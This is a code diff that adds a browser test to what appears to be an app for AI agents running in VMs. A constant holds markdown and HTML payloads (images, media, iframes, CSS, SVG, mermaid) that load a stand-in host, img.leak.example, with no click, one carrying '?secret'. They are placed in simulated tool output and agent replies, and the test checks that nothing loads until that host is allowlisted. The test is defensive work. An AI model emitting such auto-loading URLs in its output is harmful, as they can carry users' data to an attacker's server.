@@ -1,8 +1,9 @@
 import { createMemoryHistory } from "@tanstack/react-router";
-import { WS_METHODS, type VmState } from "@t3tools/contracts";
+import { TurnItemId, WS_METHODS, type VmState } from "@t3tools/contracts";
 import { DEFAULT_CLIENT_SETTINGS } from "@t3tools/contracts/settings";
 import type * as Context from "effect/Context";
 import * as Effect from "effect/Effect";
+import * as Queue from "effect/Queue";
 import * as Stream from "effect/Stream";
 import { expect, it, vi } from "vite-plus/test";
 import { page, userEvent } from "vite-plus/test/browser";
@@ -122,4 +123,121 @@ it("offers no other thread or project to mention in a VM thread", async () => {
   await mention("Answer 0 for render-host.");
   await expect.element(page.getByRole("option", { name: /Thread render-vm/ })).toBeVisible();
   await expect.element(project).toBeVisible();
+});
+
+/** What a page can write to have its reader's app load an address with no click. */
+const LEAKS = [
+  "![markdown](https://img.leak.example/a.png?secret)",
+  "- ![in a list](//img.leak.example/list.png)",
+  "[![linked](https://img.leak.example/thumb.png)](https://img.leak.example/full.png)",
+  "![clip](https://img.leak.example/b.mp4) ![song](https://img.leak.example/c.mp3)",
+  '<img src="https://img.leak.example/d.png" srcset="https://img.leak.example/2x.png 2x">',
+  '<picture><source srcset="https://img.leak.example/dark.png" media="(prefers-color-scheme: dark)"><source srcset="https://img.leak.example/light.png" media="(prefers-color-scheme: light)"><img src="https://img.leak.example/e.png"></picture>',
+  '<video src="https://img.leak.example/f.mp4" poster="https://img.leak.example/poster.png"></video>',
+  '<audio src="https://img.leak.example/g.mp3"></audio><iframe src="https://img.leak.example/"></iframe>',
+  '<div style="background: url(https://img.leak.example/css.png)" background="https://img.leak.example/bg.png">styled</div>',
+  '<svg><image href="https://img.leak.example/svg.png"/></svg><input type="image" src="https://img.leak.example/i.png">',
+  '<link rel="stylesheet" href="https://img.leak.example/x.css"><style>@import "https://img.leak.example/y.css";</style>',
+  "$\\includegraphics{https://img.leak.example/math.png}$",
+  "[a link](https://secret.leak.example/page) and https://secret.leak.example/bare",
+  "| ![cell](https://img.leak.example/cell.png) |\n| --- |",
+  "```mermaid\nflowchart LR\n  A[<img src='https://img.leak.example/m.png'>]\n```",
+].join("\n\n");
+
+/** Addresses of `host` that the page holds anywhere but in a link to click or text to copy. */
+const loadsFrom = (host: string) => [
+  ...[...document.querySelectorAll("*")].flatMap((element) =>
+    [...element.attributes]
+      .filter(
+        ({ name, value }) =>
+          value.includes(host) &&
+          name !== "data-markdown-copy" &&
+          name !== "aria-label" &&
+          name !== "title" &&
+          !(element.localName === "a" && name === "href"),
+      )
+      .map(({ name, value }) => `${element.localName}[${name}] ${value}`),
+  ),
+  ...performance
+    .getEntriesByType("resource")
+    .map(({ name }) => name)
+    .filter((name) => name.includes(host)),
+];
+
+it("loads nothing a VM thread wrote from a host outside its allowlist until it is allowed", async () => {
+  const written = (name: string) => {
+    const thread = threadWithHistory(name, 1);
+    const [question, answer] = thread.items;
+    return {
+      ...thread,
+      items: [
+        { ...question!, text: `Look at ![mine](https://img.leak.example/user.png)` },
+        {
+          ...answer!,
+          id: TurnItemId.make(`${name}-tool`),
+          type: "dynamic_tool",
+          toolName: "browse",
+          toolIcon: {
+            _tag: "website",
+            pageUrl: "https://img.leak.example/page",
+            faviconUrl: "https://img.leak.example/tool.ico",
+          },
+          input: { url: "https://img.leak.example/page" },
+          output: LEAKS,
+        },
+        { ...answer!, ordinal: 5, text: `Written by ${name}.\n\n${LEAKS}` },
+      ] as typeof thread.items,
+    };
+  };
+  const vm = written("leaky-vm");
+  using _environment = installFakeEnvironment([vm], { vmAvailability: { available: true } });
+  let vmState: VmState = { status: "running", allowlist: ["*.other.example"] };
+  const watchers = new Set<Queue.Enqueue<VmState>>();
+  using _vmState = answerRpc(WS_METHODS.subscribeVmState, () =>
+    Stream.callback<VmState>((queue) =>
+      Effect.sync(() => {
+        watchers.add(queue);
+        Queue.offerUnsafe(queue, vmState);
+      }),
+    ),
+  );
+  __setClientSettingsForTests({
+    ...DEFAULT_CLIENT_SETTINGS,
+    onboardingCompletedAt: "2026-01-01T00:00:00.000Z",
+  });
+  const router = getRouter(
+    createMemoryHistory({ initialEntries: [`/${ENVIRONMENT_ID}/${vm.id}`] }),
+  );
+  await router.load();
+  await using _app = await render(<AppRoot router={router} />, { router: false });
+  await expect.element(page.getByText("Written by leaky-vm.")).toBeInTheDocument();
+  // The tool call, with its icon.
+  await page.getByRole("button", { name: /^Worked for/ }).click();
+  await expect.element(page.getByText(/browse/i).first()).toBeInTheDocument();
+  await expect
+    .element(page.getByText(/markdown · This site isn't allowed in this thread/))
+    .toBeInTheDocument();
+  await expect
+    .element(page.getByRole("link", { name: "https://img.leak.example/a.png?secret" }))
+    .toHaveAttribute("href", "https://img.leak.example/a.png?secret");
+  expect(loadsFrom("leak.example")).toEqual([]);
+  expect(loadsFrom("google.com")).toEqual([]);
+
+  const allow = (allowlist: ReadonlyArray<string>) => {
+    vmState = { ...vmState, allowlist };
+    for (const queue of watchers) Queue.offerUnsafe(queue, vmState);
+  };
+  allow(["img.leak.example"]);
+  await vi.waitFor(() =>
+    expect(loadsFrom("img.leak.example")).toEqual(
+      expect.arrayContaining([
+        "video[src] https://img.leak.example/b.mp4",
+        "img[src] https://img.leak.example/tool.ico",
+      ]),
+    ),
+  );
+  // Asked for, and not there.
+  await expect.element(page.getByText("Image unavailable · markdown")).toBeInTheDocument();
+  expect(loadsFrom("secret.leak.example")).toEqual([]);
+  expect(loadsFrom("google.com")).toEqual([]);
 });
